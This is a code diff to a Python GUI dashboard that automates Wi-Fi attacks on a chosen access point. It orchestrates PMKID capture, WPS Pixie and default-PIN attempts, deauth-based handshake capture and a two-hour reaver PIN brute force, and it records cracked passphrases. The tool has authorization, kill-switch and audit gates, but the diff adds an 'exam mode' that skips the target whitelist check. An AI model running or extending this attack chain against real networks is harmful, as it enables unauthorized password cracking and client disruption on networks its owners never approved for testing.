+        old_order = getattr(self, "_ap_display_order", None) or []
+        order = [fresh[ap["bssid"]] for ap in old_order
+                 if ap["bssid"] in fresh]
+        known = {ap["bssid"] for ap in order}
+        order += [ap for ap in sort_aps(self.aps, "signal")
+                  if ap["bssid"] not in known]
+        self._ap_display_order = order
+        texts = [f"{ap['ssid']} …{ap['bssid'][-8:]} "
+                 f"CH{ap['channel']} {ap['power']}dBm" for ap in order]
+        for box in (self.ap_list, self.dash_ap_list):
+            self._sync_listbox(box, texts)
+        if sel_bssid:
+            for idx, ap in enumerate(order):
+                if ap["bssid"] == sel_bssid:
+                    self._syncing_ap_selection = True
+                    try:
+                        self.ap_list.selection_set(idx)
+                        self.dash_ap_list.selection_set(idx)
+                    finally:
+                        self._syncing_ap_selection = False
+                    break
+
+    @staticmethod
+    def _sync_listbox(box, texts) -> None:
+        """Reconcile a Listbox to texts in place, no wholesale rebuild."""
+        current = list(box.get(0, "end"))
+        if current == texts:
+            return
+        yview = box.yview()
+        while len(current) > len(texts):
+            box.delete(len(current) - 1)
+            current.pop()
+        for idx, text in enumerate(texts):
+            if idx < len(current):
+                if current[idx] != text:
+                    box.delete(idx)
+                    box.insert(idx, text)
+            else:
+                box.insert("end", text)
+        box.yview_moveto(yview[0])
+
+    def _copy_selected_ap(self, event=None) -> str:
+        # ap-list-stable-v1: Ctrl+C / right-click copies the full
+        # AP line (full BSSID); Listbox text itself is not selectable.
+        order = getattr(self, "_ap_display_order", None) or []
+        ap = None
+        if event is not None and getattr(event, "num", None) == 3:
+            idx = event.widget.nearest(event.y)
+            if 0 <= idx < len(order):
+                ap = order[idx]
+                self._syncing_ap_selection = True
+                try:
+                    self.ap_list.selection_clear(0, "end")
+                    self.ap_list.selection_set(idx)
+                    self.dash_ap_list.selection_clear(0, "end")
+                    self.dash_ap_list.selection_set(idx)
+                finally:
+                    self._syncing_ap_selection = False
+        if ap is None:
+            ap = self._selected_ap()
+        if not ap:
+            return "break"
+        line = (f"{ap['ssid']} {ap['bssid']} "
+                f"CH{ap['channel']} {ap['power']}dBm")
+        self.root.clipboard_clear()
+        self.root.clipboard_append(line)
+        self.log(f"已复制 AP：{line}")
+        return "break"
 
     def _on_dev_sort(self, col: str) -> None:
         key = {"信号dBm": "signal", "数据包数": "packets", "MAC": "mac"}.get(col)
@@ -1238,6 +1789,10 @@ class Dashboard:
             ("hashcat 可用", bool(shutil.which("hashcat")), "which hashcat"),
             ("本地 AI 已连接", ok, via),
             ("PMKID 工具", pmkid_ok, "hcxdumptool + hcxpcapngtool（缺失则 PMKID 按钮禁用）"),
+            ("reaver", bool(shutil.which("reaver")), "WPS 链"),
+            ("aireplay-ng", bool(shutil.which("aireplay-ng")), "注入测试/deauth"),
+            ("airodump-ng", bool(shutil.which("airodump-ng")), "扫描/抓包"),
+            ("bully（可选）", bool(shutil.which("bully")), "第二 WPS 引擎，缺失跳过"),
             ("范围白名单已加载", len(self.scope.entries) > 0, f"{len(self.scope.entries)} 条"),
             ("授权校验（有效期+哈希）", self.scope.authorization_ok(), self.scope.auth_reason),
             ("Kill Switch 状态", not self.killswitch.is_locked(),
@@ -1245,11 +1800,19 @@ class Dashboard:
         ]
 
     def _refresh_preflight(self) -> None:
-        parts = []
-        for name, good, detail in self._preflight_items():
-            mark = "演示" if good is None else ("✓" if good else "✗")
-            parts.append(f"{mark} {name}（{detail}）")
-        self.preflight_lbl.config(text="自检： " + "  ".join(parts))
+        """platform-complete-v1: compute off main thread."""
+        def _work():
+            try:
+                parts = []
+                for name, good, detail in self._preflight_items():
+                    mark = "演示" if good is None else ("✓" if good else "✗")
+                    parts.append(f"{mark} {name}（{detail}）")
+                self._ui_queue.put(
+                    ("preflight", "自检： " + "  ".join(parts)))
+            except Exception as exc:
+                self._ui_queue.put(("log", f"自检刷新异常：{exc!r}"))
+        threading.Thread(target=_work, daemon=True,
+                         name="preflight").start()
 
     def _build_nic_rows(self) -> None:
         """(Re)build the NIC panel rows from detected interfaces.
@@ -1301,7 +1864,16 @@ class Dashboard:
                               ).pack(side="left", padx=1)
 
     def _refresh_nic(self) -> None:
-        rows = nic.interface_status()
+        """platform-complete-v1: detect off main thread."""
+        def _work():
+            try:
+                self._ui_queue.put(("nic_rows", nic.interface_status()))
+            except Exception as exc:
+                self._ui_queue.put(("log", f"网卡刷新异常：{exc!r}"))
+        threading.Thread(target=_work, daemon=True,
+                         name="nic-refresh").start()
+
+    def _apply_nic_rows(self, rows) -> None:
         if {r["name"] for r in rows} != set(self._nic_rows):
             self._build_nic_rows()
         for row in rows:
@@ -1343,6 +1915,7 @@ class Dashboard:
         # without bound and the Text widget with it (see the module
         # constants above); the widget is trimmed in chunks so a
         # flood pays one delete per chunk, not one per line.
+        line = redact_line(line)  # platform-complete-v1
         self._log_lines.append(line)
         if len(self._log_lines) > LOG_MAX_LINES:
             del self._log_lines[:len(self._log_lines) - LOG_MAX_LINES]
@@ -1357,15 +1930,64 @@ class Dashboard:
         except tk.TclError:
             pass
 
+    def _transition_checked(self, tid, state, **kw) -> bool:
+        """platform-complete-v1: transition + verify DB state.
+        Already-in-state counts as success; anything else logs."""
+        try:
+            self.store.transition(tid, state, **kw)
+        except Exception as exc:
+            task = self.store.get_task(tid)
+            if task and task.get("state") == state:
+                return True
+            self.log(f"任务 #{tid} 状态转换到 {state} 失败：{exc}")
+            return False
+        task = self.store.get_task(tid)
+        return bool(task and task.get("state") == state)
+
+    def restore_card(self, reason: str = "") -> bool:
+        """platform-complete-v1: idempotent card hand-back.
+
+        Physical card left in monitor mode -> managed; then
+        nmcli managed yes. rc checked, never falsely reported.
+        Safe from worker/main/atexit (lock + released flag).
+        """
+        if getattr(self, "demo", False):
+            return True
+        with self._restore_lock:
+            attack = getattr(self, "_attack_iface", "wlan1")
+            ok = True
+            try:
+                mode = nic._live_mode(attack)
+            except Exception:
+                mode = ""
+            cmds = []
+            if mode == "monitor" and not nic.is_virtual_iface(attack):
+                cmds += nic.restore_physical_commands(attack)
+            cmds.append(["nmcli", "dev", "set", attack,
+                         "managed", "yes"])
+            for res in nic.run_commands(cmds, timeout=15):
+                if res.get("rc") != 0:
+                    ok = False
+                    msg = (f"网卡 {attack} 交回失败"
+                           f"（{reason}）：{' '.join(res['cmd'])} "
+                           f"rc={res.get('rc')} {res.get('out','')[:100]}")
+                    if threading.current_thread() is threading.main_thread():
+                        self.log(msg)
+                    else:
+                        self._ui_queue.put(("log", msg))
+            if ok and self._card_released:
+                msg = f"网卡 {attack} 已交回 NetworkManager 管理（{reason}）。"
+                if threading.current_thread() is threading.main_thread():
+                    self.log(msg)
+                else:
+                    self._ui_queue.put(("log", msg))
+            self._card_released = False
+            return ok
+
     def _drain_queue(self) -> None:
-        # v0.4.10: bound the log work per tick. A flooding child
-        # used to fill the queue faster than the main thread could
-        # insert lines into the Text widget, so _drain_queue never
-        # returned and the GUI froze (sandbox: the mainloop probe
-        # fired once in 155 s). Only informational log lines are
-        # capped and dropped; progress / scan / task_done are
-        # always handled, so a task outcome can never be starved
-        # behind a log flood.
+        """platform-complete-v1: bounded log drain; progress
+        throttled/merged; task_done idempotent and audited from
+        the DB's actual state, not the requested one."""
         log_done = 0
         dropped = 0
         while True:
@@ -1373,56 +1995,93 @@ class Dashboard:
                 kind, payload = self._ui_queue.get_nowait()
             except queue.Empty:
                 break
-            if kind == "log":
-                if log_done >= LOG_MAX_PER_TICK:
-                    dropped += 1
-                    continue
-                log_done += 1
-                self.log(payload)
-            elif kind == "progress":
-                tid, parsed = payload
-                progress = None
-                speed = ""
-                if isinstance(parsed.get("progress"), (int, float)):
-                    progress = float(parsed["progress"])
-                elif isinstance(parsed.get("progress"), (tuple, list)):
-                    progress = float(parsed["progress"][2])
-                if parsed.get("speed"):
-                    speed = str(parsed["speed"])
-                self.store.update_progress(tid, progress=progress, speed=speed)
-                self._refresh_tasks()
-            elif kind == "scan":
-                aps, stations = payload
-                self.aps, self.stations = aps, stations
-                self._refresh_ap_list()
-                ap = self._selected_ap()
-                self._show_devices(ap["bssid"] if ap else "")
-                self._draw_charts()
-                self._refresh_tasks()
-            elif kind == "task_done":
-                tid, state, note = payload
-                self.parallel.unregister(tid)
-                try:
-                    self.store.transition(tid, state, note=note)
-                except ValueError:
-                    pass
-                task = self.store.get_task(tid)
-                if task is not None:
-                    if state == "已破解":
+            try:
+                if kind == "log":
+                    if log_done >= LOG_MAX_PER_TICK:
+                        dropped += 1
+                        continue
+                    log_done += 1
+                    self.log(payload)
+                elif kind == "progress":
+                    tid, parsed = payload
+                    progress = None
+                    speed = ""
+                    if isinstance(parsed.get("progress"), (int, float)):
+                        progress = float(parsed["progress"])
+                    elif isinstance(parsed.get("progress"), (tuple, list)):
+                        progress = float(parsed["progress"][2])
+                    if parsed.get("speed"):
+                        speed = str(parsed["speed"])
+                    now = time.monotonic()
+                    last = self._progress_last.get(tid, 0)
+                    if progress is not None and progress < 100 \
+                            and now - last < 1.0:
+                        continue
+                    self._progress_last[tid] = now
+                    self.store.update_progress(
+                        tid, progress=progress, speed=speed)
+                    self._refresh_tasks()
+                elif kind == "task_field":
+                    tid, fields = payload
+                    self.store.update_progress(tid, **fields)
+                elif kind == "psk":
+                    tid, psk = payload
+                    self._cracked_psk[tid] = psk
+                elif kind == "scan":
+                    gen, aps, stations = payload
+                    if gen != self._scan_generation:
+                        continue
+                    self.aps, self.stations = aps, stations
+                    self._aps_updated_at = time.monotonic()
+                    self._refresh_ap_list()
+                    ap = self._selected_ap()
+                    self._show_devices(ap["bssid"] if ap else "")
+                    self._draw_charts()
+                    self._refresh_tasks()
+                elif kind == "web_result":
+                    wname, wresult = payload
+                    self._web_show_result(wname, wresult)
+                elif kind == "preflight":
+                    self.preflight_lbl.config(text=payload)
+                elif kind == "nic_rows":
+                    self._apply_nic_rows(payload)
+                elif kind == "defense_result":
+                    self._defense_lbl.config(text=payload)
+                elif kind == "refresh_nic":
+                    self._refresh_nic()
+                    self._refresh_preflight()
+                elif kind == "task_done":
+                    if isinstance(payload, dict):
+                        tid = payload["tid"]
+                        state = payload["status"]
+                        note = payload["note"]
+                    else:
+                        tid, state, note = payload
+                    if tid in self._done_reported:
+                        continue
+                    self._done_reported.add(tid)
+                    self._transition_checked(tid, state, note=note)
+                    task = self.store.get_task(tid)
+                    actual = task.get("state") if task else state
+                    if task is not None and actual != state:
+                        self.log(f"任务 #{tid} 实际状态 {actual}，"
+                                 f"与上报 {state} 不符，按实际记录。")
+                    if task is not None:
                         if not self._audit_event(
-                                "执行", action=f"任务 #{tid} {task['method']} 已破解",
+                                "执行",
+                                action=f"任务 #{tid} {task['method']} {actual}",
                                 target=f"{task['ssid']} {task['bssid']}",
-                                detail_ref=f"握手文件：{task.get('handshake_file', '')}",
-                                result="已破解"):
+                                detail_ref=redact_line(note),
+                                result=actual):
                             self._audit_fail_closed("任务完成审计写入")
-                    elif state == "失败":
-                        if not self._audit_event(
-                                "执行", action=f"任务 #{tid} {task['method']} 失败",
-                                target=f"{task['ssid']} {task['bssid']}",
-                                detail_ref=note, result="失败：已入验证队列"):
-                            self._audit_fail_closed("任务完成审计写入")
-                self._refresh_tasks()
-                self._refresh_queue()
+                        self._write_evidence_pack(task, actual, note)
+                    self._refresh_tasks()
+                    self._refresh_queue()
+                    if not self.store.attacking_tasks() \
+                            and self.parallel.active_count() == 0:
+                        self.restore_card(reason="任务结束")
+            except Exception as exc:
+                self.log(f"队列处理异常（{kind}）：{exc!r}")
         if dropped:
             self.log(f"[日志限流：本轮丢弃 {dropped} 行子进程输出，"
                      f"只保留前 {LOG_MAX_PER_TICK} 行]")
@@ -1522,19 +2181,68 @@ class Dashboard:
                                   minvalue=minvalue, maxvalue=maxvalue)
 
     # -- NIC actions (P0) -----------------------------------------------------
+    # nic-oneclick-v1: wlan1「启动」一键走完连接 + 重建监听口 +
+    # 刷新自检，不用再单独点「重建监听口」（2026-12-10 真机：
+    # 只点启动只跑 nmcli connect，wlan1mon 不存在、自检一直 ✗）。
+    def _start_wlan1_oneclick(self, iface: str) -> None:
+        # Step 1: the existing connect step, exact commands and
+        # log format as the generic NIC start path below.
+        try:
+            cmds = nic.start_interface_commands(iface)
+            results = nic.run_commands(cmds)
+        except Exception as exc:  # noqa: BLE001
+            self.log(f"一键启动：网卡 {iface} 连接失败：{exc}，仍尝试重建监听口。")
+            results = []
+        for res in results:
+            self.log(f"网卡 {iface} start：{' '.join(res['cmd'])} → rc={res['rc']} {res['out'][:120]}")
+        if results and any(res.get("rc") != 0 for res in results):
+            self.log(f"一键启动：网卡 {iface} 连接未成功（见上 rc），仍尝试重建监听口。")
+        # Step 2: rebuild the monitor interface, unless it is
+        # already ready or a live scan is using it — rebuilding
+        # deletes the interface under a running airodump, and
+        # re-adding a ready one is a non-problem that used to log
+        # a scary rc error. Both skips are logged, never silent.
+        ready, reason = nic.wlan1mon_ready(self._monitor_iface)
+        if ready:
+            self.log(f"一键启动：{self._monitor_iface} 已就绪（{reason}），不重建监听口。")
+        elif self._scan_proc is not None or getattr(self, "_scan_starting", False):
+            self.log(f"一键启动：实时扫描正在运行，不重建监听口"
+                     f"（{self._monitor_iface} 未就绪：{reason}），扫描保持不变。")
+        else:
+            self.log(f"一键启动：接着重建监听口 {self._monitor_iface}。")
+            try:
+                # nic-oneclick-v1: reuse the 重建监听口 handler
+                # itself — same commands, logging, alert and
+                # refresh as clicking that button.
+                self._rebuild_monitor()
+            except Exception as exc:  # noqa: BLE001
+                self.log(f"一键启动：重建监听口失败：{exc}")
+        # Step 3: refresh rows + self-check so ✗/✓ reflects the
+        # result of this click (rebuild already refreshed; doing
+        # it again is idempotent and covers the skip/failure
+        # paths, where the self-check must stay ✗).
+        self._refresh_nic()
+        self._refresh_preflight()
+
     def _on_nic_action(self, iface: str, action: str) -> None:
-        if iface == "eth0":
+        if action != "stop" and self._radio_busy_refuse("网卡操作"):
+            return
+        if iface == "eth0" or not nic.is_wireless(iface):
             self.log("eth0 仅显示状态，不可停/不可切。")
             return
         if self.demo:
             self.log(f"演示模式：网卡操作 {iface} {action} 未执行（样例）。")
+            return
+        if action == "start" and iface == "wlan1":
+            self._start_wlan1_oneclick(iface)
             return
         if action == "stop":
             # Stop tasks using the interface first, then the interface.
             self.on_stop()
             cmds = nic.stop_interface_commands(iface)
         elif action == "start":
-            cmds = nic.start_interface_commands(iface)
+            cmds = nic.start_interface_commands(
+                iface, parent=self._attack_iface)
         elif action == "switch":
             if iface == self._monitor_iface:
                 ready, _ = nic.wlan1mon_ready(self._monitor_iface)
@@ -1575,247 +2283,549 @@ class Dashboard:
         self._refresh_preflight()
 
     # -- attack start (P0) ------------------------------------------------------
+    # attack-radio-prep-v1: 攻击开始前先独占网卡。2026-12-12 真机
+    # 任务 #22：实时扫描全信道跳频和 reaver 定信道抢同一张卡，
+    # 关联一直超时；一键停止删掉 wlan1mon 后任务 #23 直接
+    # No such device。修法：停扫描、确认监听口在，不在就自动
+    # 重建，重建还不行就不建任务、不盲跑。
+    def _prepare_radio_for_attack(self, method_name: str) -> bool:
+        if self.demo:
+            return True
+        if self._scan_proc is not None or getattr(self, "_scan_starting", False):
+            self.log(f"攻击开始前自动停止实时扫描（{method_name} 要独占"
+                     f"{self._monitor_iface} 定信道，扫描跳频会抢卡）。")
+            self._stop_scan_procs()
+            self.log("实时扫描已停，网卡交给攻击任务（未触发 Kill Switch）。")
+        ready, reason = nic.wlan1mon_ready(self._monitor_iface)
+        if ready:
+            self.log(f"监听口 {self._monitor_iface} 就绪（{reason}）。")
+            return True
+        self.log(f"监听口 {self._monitor_iface} 未就绪（{reason}），"
+                 "攻击开始前自动重建。")
+        # attack-radio-prep-v1: reuse the 重建监听口 handler —
+        # same commands, logging, alert and refresh as the button.
+        # Scan is already stopped above, so its scan-running
+        # refusal cannot trigger here.
+        self._rebuild_monitor()
+        ready, reason = nic.wlan1mon_ready(self._monitor_iface)
+        if ready:
+            self.log(f"监听口 {self._monitor_iface} 已重建就绪（{reason}）。")
+            return True
+        self.log(f"攻击未启动：重建后 {self._monitor_iface} 仍未就绪"
+                 f"（{reason}），不盲跑。")
+        return False
+
+    def _release_card_from_nm(self, q=None, cancel=None) -> bool:
+        """platform-complete-v1: managed-no AFTER channel switch
+        (disconnect needs NM or iw first), rc checked."""
+        if cancel is not None and cancel.is_set():
+            return False
+        attack_iface = getattr(self, "_attack_iface", "wlan1")
+        ok = True
+        for res in nic.run_commands(
+                [["nmcli", "dev", "set", attack_iface,
+                  "managed", "no"]], timeout=15):
+            if res.get("rc") != 0:
+                ok = False
+            msg = (f"网卡 {attack_iface} 交出 NetworkManager 管理"
+                   f"→ rc={res.get('rc')}")
+            if q is not None:
+                q.put(("log", msg))
+            else:
+                self.log(msg)
+        if ok:
+            self._card_released = True
+        return ok
+
+    def _ensure_radio_worker(self, q, channel) -> bool:
+        """platform-complete-v1: step-to-step radio verification
+        from a worker (no Tk): monitor ready, else rebuild with
+        correct parent + bounce + channel switch."""
+        ready, reason = nic.wlan1mon_ready(self._monitor_iface)
+        if ready:
+            return True
+        q.put(("log", f"射频复查：监听口未就绪（{reason}），重建中…"))
+        cmds = nic.start_interface_commands(
+            self._monitor_iface, parent=self._attack_iface,
+            channel=int(channel) if str(channel).isdigit() else 6)
+        for res in nic.run_commands(cmds, timeout=20):
+            q.put(("log", f"重建监听口：{' '.join(res['cmd'])} "
+                          f"→ rc={res.get('rc')}"))
+        ready, reason = nic.wlan1mon_ready(self._monitor_iface)
+        if not ready:
+            q.put(("log", f"射频复查失败：{reason}"))
+            return False
+        ch = int(channel) if str(channel).isdigit() else 6
+        other = 1 if ch != 1 else 6
+        nic.run_commands([
+            nic.privileged(["iw", "dev", self._monitor_iface,
+                            "set", "channel", str(other)]),
+            nic.privileged(["iw", "dev", self._monitor_iface,
+                            "set", "channel", str(ch)])], timeout=10)
+        ok, why = nic.switch_channel(ch, self._monitor_iface,
+                                     self._attack_iface)
+        q.put(("log", f"射频复查换信道 {ch}：{'PASS' if ok else 'FAIL'}（{why}）"))
+        return ok
+
+    def _injection_gate(self, tid, q, ap, cancel) -> bool:
+        """platform-complete-v1: registered, directed, fail-closed."""
+        if not shutil.which("aireplay-ng"):
+            q.put(("log", "注入测试失败：未装 aireplay-ng（fail-closed）。"))
+            return False
+        lines = []
+        side = ChainRunner(
+            log_cb=lambda line: (lines.append(line),
+                                 _put_log_bounded(q, line)),
+            cancel=cancel)
+        self.parallel.attach(tid, side)
+        try:
+            res = side.run(
+                injection_test_command(self._monitor_iface,
+                                       bssid=ap.get("bssid", "")),
+                timeout_s=40)
+        finally:
+            self.parallel.detach(tid, side)
+        if res.get("stopped") or cancel.is_set():
+            q.put(("log", "注入测试被取消。"))
+            return False
+        if res.get("timed_out"):
+            q.put(("log", "注入测试超时（fail-closed，未跑攻击链）。"))
+            return False
+        ok, reason = parse_injection_output("\n".join(lines))
+        q.put(("log", f"注入测试：{reason}"))
+        return ok
+
+    def _wps_outcome(self, tid, q, parsed, res, label):
+        """platform-complete-v1: shared WPS verdict; PIN-only is
+        not cracked; locked/assoc/rate distinguished."""
+        if parsed.get("psk"):
+            q.put(("psk", (tid, parsed["psk"])))
+            q.put(("task_field", (tid, {"progress": 100.0,
+                                        "wps_status": f"{label}已破解"})))
+            return _outcome("已破解", f"{label}已破解：PSK 仅任务详情可见",
+                            "cracked", tid=tid)
+        if res.get("watchdog"):
+            return _outcome("失败", f"{label}看门狗退出：{res['watchdog']}",
+                            "assoc_fail", tid=tid)
+        if res.get("stopped"):
+            return _outcome("失败", f"{label}被取消", "cancelled", tid=tid)
+        if parsed.get("pin"):
+            return _outcome("失败", f"{label}只得到 PIN，未取得 PSK",
+                            "wps_pin_only", tid=tid)
+        if parsed.get("locked_hint"):
+            return _outcome("失败", "WPS 已锁定", "wps_locked", tid=tid)
+        if parsed.get("rate_limited"):
+            return _outcome("失败", "WPS 限速", "wps_rate_limited",
+                            tid=tid)
+        if parsed.get("assoc_fail"):
+            return _outcome("失败", "WPS 关联失败（AP 未回应）",
+                            "assoc_fail", tid=tid)
+        if res.get("timed_out"):
+            return _outcome("失败", f"{label}超时", "timeout", tid=tid)
+        return _outcome("失败", f"{label}未破解：看日志原文",
+                        "failed", tid=tid)
+
+    def _run_wps_default_pins(self, tid, ap, runner, q, cancel=None):
+        for pin in DEFAULT_WPS_PINS:
+            if cancel is not None and cancel.is_set():
+                return _outcome("失败", "默认 PIN 被取消", "cancelled",
+                                tid=tid)
+            q.put(("log", "自动链：试默认 PIN…"))
+            res = runner.run(
+                wps_pin_command(ap["bssid"], str(ap["channel"]), pin,
+                                iface=self._monitor_iface),
+                timeout_s=120, parser=parse_reaver_line)
+            out = self._wps_outcome(tid, q, res["parsed"], res, "默认 PIN")
+            if out["kind"] in ("cracked", "wps_locked", "cancelled"):
+                return out
+        return _outcome("失败", "默认 PIN 全部未中", "failed", tid=tid)
+
+    def _run_wps_brute(self, tid, ap, runner, q, cancel=None):
+        q.put(("log", "自动链：WPS PIN 暴力开始（最长 2 小时，"
+                      "一键停止可中断；AP 锁定则无解）。"))
+        res = runner.run(
+            wps_brute_command(ap["bssid"], str(ap["channel"]),
+                              iface=self._monitor_iface),
+            timeout_s=7200, parser=parse_reaver_line)
+        return self._wps_outcome(tid, q, res["parsed"], res, "PIN 暴力")
+
+    def _run_auto(self, tid, ap, runner, q, cancel=None,
+                  backend="aireplay-ng"):
+        """platform-complete-v1: structured outcomes; only cracked
+        (or cancel) ends the chain — hash exhausted continues to
+        PIN brute; WPS locked skips remaining WPS steps; every
+        step exception is logged and the chain continues."""
+        cancel = cancel or threading.Event()
+        steps = []
+        ok_pmkid, _ = pmkid_tools_present()
+        if ok_pmkid:
+            steps.append(("PMKID", lambda: self._run_pmkid(
+                tid, ap, runner, q, cancel=cancel)))
+        else:
+            q.put(("log", "自动链：PMKID 工具缺失，跳过这一步。"))
+        steps += [
+            ("Pixie", lambda: self._run_wps(tid, ap, runner, q,
+                                            cancel=cancel)),
+            ("默认PIN", lambda: self._run_wps_default_pins(
+                tid, ap, runner, q, cancel=cancel)),
+            ("握手", lambda: self._run_handshake(
+                tid, ap, runner, q, window_s=180, cancel=cancel,
+                backend=backend)),
+            ("PIN暴力", lambda: self._run_wps_brute(
+                tid, ap, runner, q, cancel=cancel)),
+        ]
+        wps_steps = {"Pixie", "默认PIN", "PIN暴力"}
+        wps_locked = False
+        last = _outcome("失败", "自动链全部方法未破解", "failed", tid=tid)
+        for name, fn in steps:
+            if cancel.is_set() or self.killswitch.is_locked():
+                q.put(("log", "自动链中止：已取消或 Kill Switch 锁定。"))
+                return _outcome("失败", "自动链被取消", "cancelled",
+                                tid=tid)
+            if wps_locked and name in wps_steps:
+                q.put(("log", f"自动链：WPS 已锁定，跳过 {name}。"))
+                continue
+            if name != "PMKID" and not self._ensure_radio_worker(
+                    q, ap.get("channel", 6)):
+                last = _outcome("失败", f"{name} 前射频未就绪",
+                                "radio_fail", tid=tid)
+                continue
+            q.put(("log", f"自动链：开始 {name}…"))
+            try:
+                out = fn()
+            except Exception as exc:
+                q.put(("log", f"自动链：{name} 异常 {exc!r}，继续下一步。"))
+                out = _outcome("失败", f"{name} 异常：{exc}",
+                               "exception", tid=tid)
+            if not isinstance(out, dict):
+                out = last
+            last = out
+            q.put(("log", f"自动链：{name} 结果 {out['status']}"
+                          f"（{out['note']}）"))
+            if out["kind"] == "wps_locked":
+                wps_locked = True
+            if out["kind"] in ("cracked", "cancelled"):
+                return out
+        return _outcome(
+            "失败",
+            f"自动链全部方法未破解（最后一步：{last['note']}）",
+            "failed", tid=tid)
+
+    def _hand_card_back_to_nm(self) -> None:
+        """platform-complete-v1: alias of restore_card."""
+        self.restore_card(reason="任务结束")
+
+    def _write_evidence_pack(self, task, state, note) -> None:
+        """platform-polish-v1: per-task evidence file, no PIN/PSK."""
+        try:
+            out_dir = os.path.join(self._base_dir, "reports")
+            os.makedirs(out_dir, exist_ok=True)
+            stamp = time.strftime("%Y%m%d-%H%M%S")
+            path = os.path.join(
+                out_dir, f"task-{task['id']}-{stamp}.md")
+            lines = [
+                f"# 任务 #{task['id']} 证据包", "",
+                f"- 目标：{task.get('ssid', '')} {task.get('bssid', '')}",
+                f"- 信道：{task.get('channel', '')}",
+                f"- 方法：{task.get('method', '')}",
+                f"- 结果：{state}（{redact_line(note)}）",
+                f"- 握手文件：{task.get('handshake_file', '') or '无'}",
+                f"- 时间：{stamp}", "",
+                "## 日志尾部", "",
+                *[redact_line(l) for l in self._log_lines[-80:]],
+            ]
+            with open(path, "w", encoding="utf-8") as fh:
+                fh.write("\n".join(lines) + "\n")
+            self.log(f"证据包已写：{path}")
+        except OSError as exc:
+            self.log(f"证据包写入失败：{exc!r}")
+
+    def _defense_checks(self) -> list:
+        """platform-polish-v1: read-only local defense checks."""
+        checks = []
+        try:
+            ssh = subprocess.run(["systemctl", "is-active", "ssh"],
+                                 capture_output=True, text=True,
+                                 timeout=5)
+        except (OSError, subprocess.TimeoutExpired):
+            ssh = type("R", (), {"stdout": "未知"})()
+        checks.append(("SSH 服务", ssh.stdout.strip() or "未知",
+                       "不用就保持关闭；要用先改密钥登录"))
+        try:
+            ss = subprocess.run(["ss", "-tlnp"], capture_output=True,
+                                text=True, timeout=5)
+        except (OSError, subprocess.TimeoutExpired):
+            ss = type("R", (), {"stdout": ""})()
+        listening = [l for l in ss.stdout.splitlines()[1:]
+                     if "0.0.0.0" in l or "[::]" in l]
+        checks.append(("对外监听端口", f"{len(listening)} 个",
+                       "逐个确认是不是自己开的服务"))
+        fw = shutil.which("ufw")
+        checks.append(("防火墙 ufw", "已装" if fw else "未装",
+                       "未装时安全靠没有服务对外监听"))
+        checks.append(("Kill Switch",
+                       "已锁定" if self.killswitch.is_locked() else "未锁定",
+                       "一键停止后自动锁定"))
+        checks.append(("审计日志", "正常" if self.audit else "失败",
+                       "审计写不进时主动动作停用"))
+        return checks
+
+    def _refresh_defense(self) -> None:
+        """platform-complete-v1: defense checks on a worker."""
+        self._defense_lbl.config(text="自检中…")
+        def _work():
+            rows = [f"{n}：{v}（{note}）"
+                    for n, v, note in self._defense_checks()]
+            self._ui_queue.put(("defense_result", "\n".join(rows)))
+            self._ui_queue.put(("log", "防御自检完成。"))
+        threading.Thread(target=_work, daemon=True).start()
+        if not self._audit_event("执行", action="防御自检",
+                                  result="已启动"):
+            self.log("防御自检审计写入失败。")
+
+    def _radio_busy_refuse(self, action: str) -> bool:
+        """platform-complete-v1: radio mutex for scan/rebuild/NIC/
+        manual deauth while a radio task runs."""
+        if self.parallel.active_count() > 0:
+            self.log(f"{action}被拒：射频任务正在运行，先一键停止或等它结束。")
+            self._alert("射频占用", "已有射频任务在运行，先一键停止或等它结束。")
+            return True
+        return False
+
     def _start_attack(self, method: str) -> None:
-        # v0.4 gate: Kill Switch lock, authorization, audit health —
-        # checked BEFORE any scope check or subprocess.
+        """platform-complete-v1: gate -> scope -> freshness ->
+        confirm -> prepare -> create+transition(verified) ->
+        audit -> reserve slot on main thread -> worker."""
         allowed, gate_reason = self._gate_active_action("attack")
         if not allowed:
             self.log(f"主动动作被拒：{gate_reason}")
             self._alert("主动动作被拒", gate_reason)
-            self._audit_event("拒绝", action=f"开始攻击 {method}",
-                              result=f"拒绝：{gate_reason}")
+            if not self._audit_event("拒绝", action=f"开始攻击 {method}",
+                                     result=f"拒绝：{gate_reason}"):
+                self.log("拒绝审计写入失败。")
+            return
+        if self.parallel.active_count() > 0:
+            self._alert("射频占用", "已有射频任务在运行（单射频互斥），"
+                        "先一键停止或等它结束。")
             return
         ap = self._selected_ap()
         if not ap:
             self._alert("未选目标", "请先在 AP 列表里点选一个目标。")
             return
-        ok, reason = self.scope.check(ssid=ap["ssid"], bssid=ap["bssid"])
-        if not ok:
-            self.log(f"越界拒绝：{reason}，未启动任何子进程。")
-            self._alert("越界拒绝", reason)
-            return
+        ap = dict(ap)
+        if self._exam_mode():
+            reason = "考试模式：白名单检查跳过"
+            self.log("考试模式：白名单检查跳过（目标现场发现，边界为锁定快照 + Kill Switch）。")
+        else:
+            ok, reason = self.scope.check(ssid=ap["ssid"],
+                                          bssid=ap["bssid"])
+            if not ok:
+                self.log(f"越界拒绝：{reason}，未启动任何子进程。")
+                self._alert("越界拒绝", reason)
+                return
+        if not self.demo:
+            latest = next((a for a in self.aps
+                           if a["bssid"] == ap["bssid"]), None)
+            if latest is not None and \
+                    str(latest["channel"]) != str(ap["channel"]):
+                self.log(f"信道已更新：{ap['ssid']} 旧信道 {ap['channel']} "
+                         f"→ 最新扫描信道 {latest['channel']}，按新信道跑。")
+                ap["channel"] = latest["channel"]
+            if latest is not None:
+                ap["power"] = latest.get("power", ap.get("power", ""))
+            updated = getattr(self, "_aps_updated_at", None)
+            age = None if updated is None else time.monotonic() - updated
+            if age is None or age > 120:
+                age_text = "未知" if age is None else f"{int(age)} 秒前"
+                self.log(f"攻击未启动：AP 数据已过期（{age_text}），不盲跑。")
+                self._alert("AP 数据已过期",
+                            f"扫描数据是{age_text}的，先实时扫描确认信道。")
+                if not self._audit_event(
+                        "拒绝", action=f"开始攻击 {method}",
+                        target=f"{ap['ssid']} {ap['bssid']}",
+                        result=f"拒绝：AP 数据过期（{age_text}）"):
+                    self.log("拒绝审计写入失败。")
+                return
+            try:
+                power = int(ap.get("power") or 0)
+            except (TypeError, ValueError):
+                power = 0
+            if power and power <= -80:
+                self.log(f"信号警告：{ap['ssid']} {power}dBm 很弱，"
+                         "关联/deauth 可能无回应，建议靠近目标。")
         if method == "pmkid":
             ok2, reason2 = pmkid_tools_present()
             if not ok2:
-                # No dead end: the documented fallback for missing
-                # PMKID tools is the handshake chain (see
-                # FAIL_NEXT_STEP["no_pmkid_tool"]). Offer it and
